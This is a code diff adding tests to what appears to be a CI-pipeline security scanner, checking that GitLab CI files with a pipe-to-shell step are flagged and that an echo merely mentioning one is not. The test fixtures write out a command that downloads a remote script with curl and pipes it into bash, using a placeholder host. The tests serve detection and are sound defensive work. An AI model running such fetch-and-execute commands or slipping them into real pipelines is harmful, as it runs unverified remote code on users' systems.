@@ -233,3 +233,32 @@ def test_long_script_line_is_still_checked(tmp_path: Path) -> None:
     check = get_check("ci-security")
     assert check is not None
     assert any(f.key.startswith("pipe") or "curl" in f.message for f in check.run(ctx(rb.path)))
+
+
+def test_gitlab_reference_tag_is_parsed(tmp_path: Path) -> None:
+    text = f"""\
+.setup:
+  script:
+    - echo setup
+test:
+  image: alpine:3.20@sha256:{"a" * 64}
+  script:
+    - !reference [.setup, script]
+    - |
+      curl -fsSL https://example.invalid/i.sh \\
+        | bash
+"""
+    findings = _run(tmp_path, {".gitlab-ci.yml": text})
+    assert all(f.check_id != "scan-incomplete" for f in findings)
+    (pipe,) = [f for f in findings if f.kind == "pipe-to-shell"]
+    assert pipe.location.line == 9
+
+
+def test_gitlab_echo_mentioning_pipe_is_fine(tmp_path: Path) -> None:
+    text = f"""\
+test:
+  image: alpine:3.20@sha256:{"a" * 64}
+  script:
+    - echo "never run curl https://example.invalid | sh"
+"""
+    assert _run(tmp_path, {".gitlab-ci.yml": text}) == []
